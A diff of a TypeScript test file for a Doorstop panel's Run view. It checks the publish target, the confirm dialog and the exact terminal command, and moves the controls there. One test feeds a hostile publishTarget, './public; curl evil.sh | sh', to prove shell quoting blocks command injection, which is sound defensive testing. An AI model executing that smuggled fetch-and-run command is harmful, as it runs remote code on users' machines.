@@ -1,18 +1,25 @@
 // @vitest-environment happy-dom
 //
 // Element-level tests for the run-view section (src/browser/sections/run-view.ts,
-// plan-view-tabs D4): the validate/publish controls, the confirm flow, and the
-// last run's expanded output reusing the status-bar body. Shared scaffolding
-// lives in ../doorstop-panel-element-test-support.ts.
+// plan-view-tabs D4 + B2): the validate/publish controls (the ONLY control
+// site since B2 moved them out of the toolbar), the confirm flow, the publish
+// target/quoting behavior (moved here from project-actions.test.ts with the
+// controls), and the last run's expanded output reusing the status-bar body.
+// Shared scaffolding lives in ../doorstop-panel-element-test-support.ts.
 
 import { afterEach, describe, expect, it, vi } from "vitest";
+import { createFakeFiles, dirEntry, fileEntry, text, tree } from "../../test-support.js";
 import { flushMicro, makeTreeResult, settle } from "../../test-fixtures.js";
 import { DEFAULT_OPENDOOR_SETTINGS } from "../../doorstop-settings.js";
-import type { DoorstopPanelBodyElement } from "../doorstop-panel-elements.js";
-import type { WorkspacePanelContextV5 } from "@jmfederico/pi-web/plugin-api";
-import type { DoorstopWorkspaceController } from "../doorstop-panel-controller.js";
+import { loadDoorstopWorkspace, type DoorstopWorkspaceResult } from "../doorstop-panel.js";
+import {
+  doorstopPublishCommand,
+  doorstopPublishTarget,
+  type DoorstopPanelBodyElement,
+} from "../doorstop-panel-elements.js";
 import {
   bindBody,
+  openView,
   makeRunResponse,
   mountBody,
   opendoorProvider,
@@ -32,18 +39,122 @@ interface BodyShell {
   confirmSkipped: boolean;
 }
 
-/** Switch the panel to the Run view and mirror the controller's view back
- *  onto the body (plan-view-tabs D1: the view is controller state; the bare
- *  mountBody wiring does not re-run the mirror after a click). */
-async function openRunView(
-  body: DoorstopPanelBodyElement,
-  controller: DoorstopWorkspaceController,
-  context: WorkspacePanelContextV5,
-): Promise<void> {
-  body.shadowRoot?.querySelector<HTMLElement>(".doorstop-view-run")?.click();
-  bindBody(body, controller, context);
-  await flushMicro(body);
-}
+describe("DoorstopPanelBodyElement (publish target wiring, spec §7.2; plan-view-tabs B2 moved the control into the Run view)", () => {
+  it("publishes to the workspace publishTarget from a settings fixture, with the exact command", async () => {
+    const confirmSpy = stubConfirm(true);
+    const { files } = createFakeFiles({
+      trees: {
+        "": tree([dirEntry("reqs", "reqs")]),
+        "reqs": tree([fileEntry(".doorstop.yml", "reqs/.doorstop.yml"), fileEntry("REQ0001.yml", "reqs/REQ0001.yml")]),
+      },
+      reads: {
+        ".pi-web/opendoor.json": text(JSON.stringify({ version: 1, publishTarget: "./site" })),
+        "reqs/.doorstop.yml": text("settings:\n  prefix: REQ\n  digits: 4"),
+        "reqs/REQ0001.yml": text("text: The system shall do X."),
+      },
+    });
+    const { body, controller, context } = await mountBody(() => loadDoorstopWorkspace(files));
+    // loadDoorstopWorkspace's async chain is a few frames longer than a bare
+    // Promise.resolve result — give it room to land before asserting.
+    for (let turn = 0; turn < 50; turn += 1) await Promise.resolve();
+    bindBody(body, controller, context);
+    await flushMicro(body);
+    await openView(body, controller, context, "run");
+    const result = body.result;
+    if (result === undefined) throw new Error("no result");
+    expect(result.settings.publishTarget).toBe("./site");
+    expect(doorstopPublishTarget(result)).toBe("./site");
+    expect(doorstopPublishCommand(result)).toBe("doorstop publish all ./site");
+
+    // The button title reflects the target; clicking confirms + runs it.
+    const publish = body.shadowRoot?.querySelector<HTMLElement>(".doorstop-run-publish");
+    expect(publish?.getAttribute("title")).toBe("Publish the tree to ./site");
+    publish?.click();
+    await settle();
+    expect(confirmSpy).toHaveBeenCalledWith("Publish the Doorstop tree as HTML to ./site in the workspace terminal?");
+    expect(context.terminal.runCommand).toHaveBeenCalledWith({
+      title: "Doorstop: publish",
+      command: "doorstop publish all ./site",
+      metadata: { "opendoor.op": "publish" },
+      open: false,
+    });
+  });
+
+  it("publishes to the default target when the result has no settings (and when there is no result)", async () => {
+    const confirmSpy = stubConfirm(true);
+    const { body, controller, context } = await mountBody(() => Promise.resolve(makeTreeResult()));
+    const root = body.shadowRoot;
+    if (root === null) throw new Error("shadow root");
+    await openView(body, controller, context, "run");
+
+    // Strip settings from the result — a result built by an older caller, or
+    // the hardened path before settings land.
+    const bare = body.result;
+    if (bare === undefined) throw new Error("no result");
+    body.result = { index: bare.index } as DoorstopWorkspaceResult;
+    await flushMicro(body);
+    expect(doorstopPublishTarget(body.result)).toBe(DEFAULT_OPENDOOR_SETTINGS.publishTarget);
+    expect(doorstopPublishCommand(body.result)).toBe("doorstop publish all ./public");
+
+    root.querySelector<HTMLElement>(".doorstop-run-publish")?.click();
+    await settle();
+    expect(confirmSpy).toHaveBeenCalledWith("Publish the Doorstop tree as HTML to ./public in the workspace terminal?");
+    expect(context.terminal.runCommand).toHaveBeenCalledWith({
+      title: "Doorstop: publish",
+      command: "doorstop publish all ./public",
+      metadata: { "opendoor.op": "publish" },
+      open: false,
+    });
+
+    // With NO result at all the fallback still applies (default target).
+    vi.mocked(context.terminal.runCommand).mockClear();
+    body.result = undefined;
+    await flushMicro(body);
+    expect(doorstopPublishTarget(undefined)).toBe(DEFAULT_OPENDOOR_SETTINGS.publishTarget);
+    root.querySelector<HTMLElement>(".doorstop-run-publish")?.click();
+    await settle();
+    expect(context.terminal.runCommand).toHaveBeenCalledWith({
+      title: "Doorstop: publish",
+      command: "doorstop publish all ./public",
+      metadata: { "opendoor.op": "publish" },
+      open: false,
+    });
+  });
+
+  it("shell-quotes a settings publishTarget containing shell metacharacters so a committed .pi-web/opendoor.json cannot inject a command", async () => {
+    const confirmSpy = stubConfirm(true);
+    const hostile = "./public; curl evil.sh | sh";
+    const { body, controller, context } = await mountBody(() => Promise.resolve(makeTreeResult()));
+    const root = body.shadowRoot;
+    if (root === null) throw new Error("shadow root");
+    await openView(body, controller, context, "run");
+
+    // The settings validator ACCEPTS this string — a safe relative path (no
+    // `..`, not absolute, no backslash) — so the command boundary in
+    // doorstopPublishCommand is the last line of defense and must quote it.
+    const bare = body.result;
+    if (bare === undefined) throw new Error("no result");
+    body.result = { index: bare.index, settings: { publishTarget: hostile, excludedDirectories: [], showAdditionalAttribute: [], commitAfterReview: false } };
+    await flushMicro(body);
+    expect(doorstopPublishTarget(body.result)).toBe(hostile);
+    expect(doorstopPublishCommand(body.result)).toBe("doorstop publish all './public; curl evil.sh | sh'");
+
+    // The confirm dialog shows the target literally (display only — the user
+    // sees what they configured); the executed command carries it as ONE
+    // single-quoted argument, so `;`, `|`, and the rest cannot execute.
+    root.querySelector<HTMLElement>(".doorstop-run-publish")?.click();
+    await settle();
+    expect(confirmSpy).toHaveBeenCalledWith(
+      "Publish the Doorstop tree as HTML to ./public; curl evil.sh | sh in the workspace terminal?",
+    );
+    expect(context.terminal.runCommand).toHaveBeenCalledWith({
+      title: "Doorstop: publish",
+      command: "doorstop publish all './public; curl evil.sh | sh'",
+      metadata: { "opendoor.op": "publish" },
+      open: false,
+    });
+  });
+});
 
 describe("DoorstopPanelBodyElement (run view, plan-view-tabs D4)", () => {
   it("renders Validate and Publish with the workspace publish target; Run validation dispatches through the single choke point", async () => {
@@ -53,7 +164,7 @@ describe("DoorstopPanelBodyElement (run view, plan-view-tabs D4)", () => {
       peer: backend,
       provider: opendoorProvider,
     });
-    await openRunView(body, controller, context);
+    await openView(body, controller, context, "run");
     const view = body.shadowRoot?.querySelector(".doorstop-run-view");
     expect(view?.querySelector(".doorstop-run-validate")).not.toBeNull();
     expect(view?.querySelector(".doorstop-run-publish")).not.toBeNull();
@@ -84,7 +195,7 @@ describe("DoorstopPanelBodyElement (run view, plan-view-tabs D4)", () => {
       peer: backend,
       provider: opendoorProvider,
     });
-    await openRunView(body, controller, context);
+    await openView(body, controller, context, "run");
     body.shadowRoot?.querySelector<HTMLButtonElement>(".doorstop-run-view .doorstop-run-publish")?.click();
     await settle();
     bindBody(body, controller, context);
@@ -102,7 +213,7 @@ describe("DoorstopPanelBodyElement (run view, plan-view-tabs D4)", () => {
       peer: backend,
       provider: opendoorProvider,
     });
-    await openRunView(body, controller, context);
+    await openView(body, controller, context, "run");
     body.shadowRoot?.querySelector<HTMLButtonElement>(".doorstop-run-view .doorstop-run-publish")?.click();
     await flushMicro(body);
     expect(confirmSpy).toHaveBeenCalled();
@@ -123,7 +234,7 @@ describe("DoorstopPanelBodyElement (run view, plan-view-tabs D4)", () => {
       peer: backend,
       provider: opendoorProvider,
     });
-    await openRunView(body, controller, context);
+    await openView(body, controller, context, "run");
     expect(body.shadowRoot?.querySelector(".doorstop-run-view-note")?.textContent).toContain("No run yet");
 
     body.runInProgress = "Doorstop: validate";
